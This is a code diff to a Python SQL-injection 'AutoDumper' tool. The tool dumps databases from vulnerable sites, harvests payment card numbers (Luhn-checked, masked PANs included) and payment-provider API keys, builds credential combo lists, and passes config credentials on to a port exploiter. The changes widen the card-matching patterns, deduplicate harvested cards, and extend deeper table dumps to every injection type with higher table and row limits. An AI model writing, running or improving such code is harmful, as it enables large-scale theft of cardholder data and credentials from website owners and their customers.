@@ -459,7 +459,8 @@ _VAL_ADYEN        = re.compile(r'^(?:test|live)_[A-Za-z0-9]{20,}$')
 _VAL_SQUARE       = re.compile(r'^sq0[a-z]{3}-[A-Za-z0-9_-]{20,}$')
 _VAL_FLUTTERWAVE  = re.compile(r'^FLWSECK-[A-Za-z0-9]{20,}$')
 _VAL_CARD_NUM     = re.compile(r'^[1-9]\d{12,18}$')
-_VAL_MASKED_PAN   = re.compile(r'^\d{4}[*Xx]{4,8}\d{4}$')
+# v11: Expanded masked PAN to cover PCI 6+4 format: 411111******1111 (6 prefix + 2-10 mask + 4 suffix)
+_VAL_MASKED_PAN   = re.compile(r'^\d{4,6}[*Xx]{2,12}\d{4}$')
 
 
 def categorize_row(row: Dict[str, str]) -> Dict[str, list]:
@@ -558,7 +559,8 @@ def categorize_row(row: Dict[str, str]) -> Dict[str, list]:
             key_entry[col] = val_str
 
         # Card numbers — Luhn-checkable 13-19 digit strings
-        clean_val = re.sub(r'[\s\-]', '', val_str)
+        # v11: Also strip dots as separator (some systems store 4111.1111.1111.1111)
+        clean_val = re.sub(r'[\s\-.]+', '', val_str)
         if _VAL_CARD_NUM.match(clean_val) and _luhn_check(clean_val):
             card_entry[col] = val_str
         # Masked PAN (indicates card storage — DB likely has full PANs)
@@ -799,6 +801,7 @@ class AutoDumper:
         sqli_result,
         session: aiohttp.ClientSession,
         waf_name: Optional[str] = None,
+        platform_hint: Optional[str] = None,
     ) -> ParsedDumpData:
         """
         Full auto-dump pipeline for a confirmed SQLi vulnerability.
@@ -936,7 +939,7 @@ class AutoDumper:
 
             elif strat_name == "union":
                 try:
-                    dump_data = await self.dumper.targeted_dump(sqli_result, session)
+                    dump_data = await self.dumper.targeted_dump(sqli_result, session, platform_hint=platform_hint)
                     if dump_data and dump_data.total_rows > 0:
                         parsed.source = "union"
                     else:
@@ -957,7 +960,7 @@ class AutoDumper:
 
             elif strat_name == "error":
                 try:
-                    dump_data = await self.dumper.targeted_dump(sqli_result, session)
+                    dump_data = await self.dumper.targeted_dump(sqli_result, session, platform_hint=platform_hint)
                     if dump_data and dump_data.total_rows > 0:
                         parsed.source = "error"
                     else:
@@ -969,7 +972,7 @@ class AutoDumper:
             elif strat_name == "stacked":
                 if sqli_result.injection_type == "stacked":
                     try:
-                        dump_data = await self.dumper.targeted_dump(sqli_result, session)
+                        dump_data = await self.dumper.targeted_dump(sqli_result, session, platform_hint=platform_hint)
                         if dump_data and dump_data.total_rows > 0:
                             parsed.source = "stacked"
                         else:
@@ -1063,7 +1066,27 @@ class AutoDumper:
 
         # Deep-scan every cell value
         await self._deep_parse_rows(dump_data, parsed)
-        
+
+        # v10: Deduplicate cards by normalised card number
+        if parsed.cards:
+            _seen_nums: set = set()
+            _deduped: list = []
+            for entry in parsed.cards:
+                _raw = ""
+                for v in entry.values():
+                    s = re.sub(r'[\s\-.]+', '', str(v))
+                    if re.match(r'^[1-9]\d{12,18}$', s):
+                        _raw = s
+                        break
+                if _raw:
+                    if _raw in _seen_nums:
+                        continue
+                    _seen_nums.add(_raw)
+                _deduped.append(entry)
+            if len(parsed.cards) > len(_deduped):
+                logger.debug(f"[Dedup] Removed {len(parsed.cards) - len(_deduped)} duplicate card entries")
+            parsed.cards = _deduped
+
         # ── Step 4: Build combo lists ──
         self._generate_combos(dump_data, parsed)
         
@@ -1156,7 +1179,8 @@ class AutoDumper:
             logger.debug(f"[AutoDump] Dump meta save error: {e}")
         
         # ── Step 9: Deeper table pass ──
-        if dump_data.tables and sqli_result.injection_type == "union":
+        # v10: Run deeper dump for ALL injection types (not just union)
+        if dump_data.tables:
             await self._deeper_dump(sqli_result, dump_data, session, parsed)
         
         # ── Step 10: Config-cred → Port Exploiter handoff (v3.2) ──
@@ -2675,7 +2699,7 @@ class AutoDumper:
             key=lambda t: score_card_relevance(t, initial_dump.tables.get(t, [])),
             reverse=True,
         )
-        extra_tables = extra_tables[:5]  # Limit
+        extra_tables = extra_tables[:8]  # v10: increased from 5
         logger.info(f"[AutoDump] Deeper pass: {len(extra_tables)} extra tables: {extra_tables}")
         
         for table in extra_tables:
@@ -2686,7 +2710,7 @@ class AutoDumper:
                 
                 # Use existing dumper to extract rows from this table
                 rows = await self.dumper.extract_data(
-                    sqli_result, table, cols[:10], session, limit=50,
+                    sqli_result, table, cols[:10], session, limit=100,
                 )
                 if rows:
                     initial_dump.data[table] = rows
